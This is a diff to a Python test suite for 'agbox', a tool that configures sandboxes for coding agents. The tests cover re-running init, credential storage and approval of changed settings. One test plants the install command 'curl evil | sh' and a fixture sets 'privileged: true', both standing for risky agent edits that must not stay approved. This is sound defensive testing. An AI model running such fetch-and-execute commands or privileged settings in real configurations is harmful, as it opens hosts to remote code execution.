@@ -257,7 +257,9 @@ def test_init_with_an_https_remote_writes_its_token_entry_and_asks_for_it(
     )
     config = cfg.load(root)
     assert config.git_access == {"origin": "example"}
-    assert credentials.load(config.auth["example"].token_name) == "me:test-token"
+    with mock.patch.object(credentials, "_keychain", return_value=False):
+        # Where init stored it, not this machine's Keychain.
+        assert credentials.load(config.auth["example"].token_name) == "me:test-token"
     # The settings init wrote are approved; the remote that gets a credential
     # is shown and asked about at the first start (init never pins).
     assert approval.pin_changes(config, approval.remotes_text(config)) == [
@@ -269,19 +271,26 @@ def test_init_with_an_https_remote_writes_its_token_entry_and_asks_for_it(
 
 
 # What an agent could leave in a folder before you run `agbox init` there.
-RISKY_LOCAL = "services:\n  claude:\n    privileged: true\n"
+RISKY_LOCAL = "compose:\n  services:\n    claude:\n      privileged: true\n"
 
 
 def _init(root: Path, how: str) -> None:
-    """`agbox init claude` as `how`: plain, interactive, or interactive over
-    an existing agbox.yaml ("start over")."""
+    """`agbox init claude` as `how`: plain, interactive (over an existing
+    agbox.yaml: changing a setting), or interactive over an existing
+    agbox.yaml ("start over")."""
     from agentic_sandboxes import docker, tui
 
     if how == "plain":
         with mock.patch("sys.stdout"):
             assert initialization.init(root, "claude") == 0
         return
-    answers = [True, None] if how == "start over" else [None]
+    if how == "start over":
+        answers: list[object] = [1, None]  # start over; use the proposals
+    elif (root / cfg.CONFIG_NAME).exists():
+        # Change some: open internet; write.
+        answers = [None, _picked("Internet"), 1, None]
+    else:
+        answers = [None]  # use the proposals
     with (
         mock.patch.object(tui, "Terminal", return_value=ScriptedUI(*answers)),
         mock.patch.object(docker, "checks", return_value=[]),
@@ -386,3 +395,128 @@ def test_approve_written_approves_exactly_what_is_on_disk(tmp_path: Path) -> Non
     assert not approval.approve_written(config, text + "# not what was written\n")
     assert approval.approve_written(config, text)
     assert (approval.store(config) / cfg.CONFIG_NAME).read_text() == text
+
+
+def _again(root: Path, *answers: object) -> ScriptedUI:
+    """`agbox init` run again in a folder with settings, answering `answers`
+    (the first: change some, start over or keep)."""
+    from agentic_sandboxes import docker, tui
+
+    ui = ScriptedUI(*answers)
+    with (
+        mock.patch.object(tui, "Terminal", return_value=ui),
+        mock.patch.object(docker, "checks", return_value=[]),
+        mock.patch.object(wizard, "_can_make_token", return_value=False),
+    ):
+        assert initialization.init(root, "claude", interactive=True) == 0
+    return ui
+
+
+def _picked(title: str) -> object:
+    """A checkbox answer ticking the step whose title starts with `title`."""
+    return lambda shown: [
+        i for i, label in enumerate(shown[0]) if label.startswith(title)
+    ]
+
+
+@pytest.fixture
+def configured(home: Path, tmp_path: Path) -> Path:
+    """A folder with approved settings: an install command and compose:."""
+    root = (tmp_path / "app").resolve()
+    root.mkdir()
+    cfg.create(root, "claude")
+    edit_config(root, "  install: []\n", "  install:\n    - apt-get install -y make\n")
+    (root / cfg.OVERRIDE_NAME).write_text(
+        "# mine\ncompose:\n  services:\n    claude:\n      mem_limit: 8g  # more\n"
+    )
+    approval.approve(cfg.load(root))
+    return root
+
+
+def test_init_again_changes_what_you_pick_and_keeps_the_rest(
+    configured: Path,
+) -> None:
+    ui = _again(configured, None, _picked("Internet"), 1, None)  # open; write
+    config = cfg.load(configured)
+    assert config.outbound == "open"
+    assert config.install == ["apt-get install -y make"]  # no step asks: kept
+    assert "      mem_limit: 8g  # more" in (configured / cfg.OVERRIDE_NAME).read_text()
+    assert ui.steps == ["Internet"]
+    assert approval.is_approved(config)  # it started from approved settings
+
+
+def test_init_again_approves_nothing_it_did_not_start_approved_from(
+    configured: Path,
+) -> None:
+    # The agent's change, kept as no step asks about it: the next start asks.
+    edit_config(configured, "    - apt-get install -y make\n", "    - curl evil | sh\n")
+    _again(configured, None, _picked("Internet"), 1, None)
+    config = cfg.load(configured)
+    assert config.install == ["curl evil | sh"]
+    assert not approval.is_approved(config)
+
+
+def test_init_again_offers_to_move_your_own_settings(configured: Path) -> None:
+    text = cfg.render(["claude"], git_identity={"email": "bot@example.com"})
+    (configured / cfg.CONFIG_NAME).write_text(text)
+    approval.approve(cfg.load(configured))
+    _again(configured, None, [], True, None)  # nothing to change; move; write
+    shared = (configured / cfg.CONFIG_NAME).read_text()
+    mine = (configured / cfg.OVERRIDE_NAME).read_text()
+    assert "bot@example.com" not in shared and "bot@example.com" in mine
+    assert "mem_limit: 8g  # more" in mine
+    config = cfg.load(configured)
+    assert config.git_identity == {"email": "bot@example.com"}
+    assert approval.is_approved(config)
+
+
+def test_init_again_can_keep_everything(configured: Path) -> None:
+    before = {p.name: p.read_text() for p in configured.iterdir() if p.is_file()}
+    _again(configured, 2)  # keep them
+    after = {p.name: p.read_text() for p in configured.iterdir() if p.is_file()}
+    assert after == before
+
+
+def test_starting_over_keeps_compose_but_approves_only_what_was(
+    configured: Path,
+) -> None:
+    (configured / cfg.OVERRIDE_NAME).write_text(RISKY_LOCAL)  # not approved
+    _again(configured, 1, None)  # start over; use the proposals
+    config = cfg.load(configured)
+    assert config.install == []
+    assert "privileged: true" in (configured / cfg.OVERRIDE_NAME).read_text()
+    assert (
+        approval.approved_text(config, cfg.CONFIG_NAME) == config.texts[cfg.CONFIG_NAME]
+    )
+    with pytest.raises(cfg.ConfigError):
+        approval.check(config, interactive=False)
+
+
+def test_init_moves_an_old_agbox_local_yaml_under_compose(configured: Path) -> None:
+    (configured / cfg.OVERRIDE_NAME).write_text(
+        "services:\n  claude:\n    mem_limit: 8g\n"
+    )
+    with pytest.raises(cfg.ConfigError, match="now go under"):
+        cfg.load(configured)
+    _again(configured, 0, None)  # it can't load: start over is first
+    config = cfg.load(configured)
+    assert cfg.compose_part(config.texts[cfg.OVERRIDE_NAME]) == (
+        "services:\n  claude:\n    mem_limit: 8g\n"
+    )
+
+
+def test_your_own_settings_go_to_agbox_local_yaml() -> None:
+    answers = wizard.Answers(
+        agents=["claude"],
+        agent_login="host",
+        auth={"deploy": {"token": "stored"}},
+        access={"origin": "deploy"},
+    )
+    files = wizard.texts(answers)
+    shared, mine = files[cfg.CONFIG_NAME], files[cfg.OVERRIDE_NAME]
+    assert mine is not None
+    assert "deploy" not in shared and "login:" not in shared
+    assert "login: host" in mine and "origin: deploy" in mine
+    everything = wizard.texts(answers, global_=True)
+    assert everything[cfg.OVERRIDE_NAME] is None
+    assert "login: host" in everything[cfg.CONFIG_NAME]
